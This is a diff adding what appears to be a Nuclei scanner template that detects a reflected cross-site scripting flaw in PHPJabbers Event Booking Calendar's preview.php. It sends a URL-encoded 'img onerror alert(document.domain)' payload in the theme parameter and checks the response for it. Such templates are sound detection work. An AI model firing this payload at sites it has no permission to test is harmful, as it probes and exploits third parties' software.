@@ -1,0 +1,22 @@
+id: phpjabbers-event-booking-xss
+info:
+  name: PHPJabbers Event Booking Calendar - Reflected XSS
+  severity: medium
+  tags:
+  - phpjabbers
+  - xss
+  - reflected
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/scripts/event-booking-calendar/preview.php?locale=1&hide=0&theme=theme1%22%3E%3Cimg%20src%3Dx%20onerror%3Dalert(document.domain)%3Etest'
+  - '{{BaseURL}}/preview.php?locale=1&hide=0&theme=theme1%22%3E%3Cimg%20src%3Dx%20onerror%3Dalert(document.domain)%3Etest'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(body, "<img src=x onerror=alert(document.domain)>test")
+    - contains_any(body, "Event Booking Calendar", "PHPJabbers")
+    - contains(content_type, "text/html")
+    condition: and
